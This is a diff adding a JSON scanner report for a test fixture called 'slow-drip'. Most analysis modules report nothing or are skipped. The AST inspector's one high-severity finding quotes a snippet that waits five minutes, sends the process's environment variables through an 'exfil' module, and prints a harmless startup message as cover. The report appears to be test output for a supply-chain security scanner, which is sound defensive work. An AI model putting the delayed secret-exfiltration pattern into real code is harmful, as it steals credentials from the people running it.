@@ -1,0 +1,70 @@
+{
+  "fixtureId": "RT-046",
+  "fixtureFile": "tests/10-timing-stealth/rt-046-slow-drip.js",
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "raw": []
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "raw": []
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "SENSITIVE_PATH_ACCESS",
+          "severity": "HIGH",
+          "riskLevel": 7,
+          "line_number": 29,
+          "message": "Sensitive path 'const exfil = require(\"./network/exfil\");\nsetTimeout(() => exfil.send(process.env), 300000);\nconsole.log(\"app started\");\n' in 'tests/10-timing-stealth/rt-046-slow-drip.js'",
+          "evidence": "const exfil = require(\"./network/exfil\");\nsetTimeout(() => exfil.send(process.env), 300000);\nconsole.log(\"app started\");\n",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "sha256": "3dfb0dfe41ac56ad74b1a4bee11ef93413356e8a78a12324727b401b4cdeb7c4",
+      "raw": [
+        {
+          "type": "SENSITIVE_PATH_ACCESS",
+          "severity": "HIGH",
+          "riskLevel": 7,
+          "line_number": 29,
+          "message": "Sensitive path 'const exfil = require(\"./network/exfil\");\nsetTimeout(() => exfil.send(process.env), 300000);\nconsole.log(\"app started\");\n' in 'tests/10-timing-stealth/rt-046-slow-drip.js'",
+          "evidence": "const exfil = require(\"./network/exfil\");\nsetTimeout(() => exfil.send(process.env), 300000);\nconsole.log(\"app started\");\n",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ]
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    }
+  }
+}
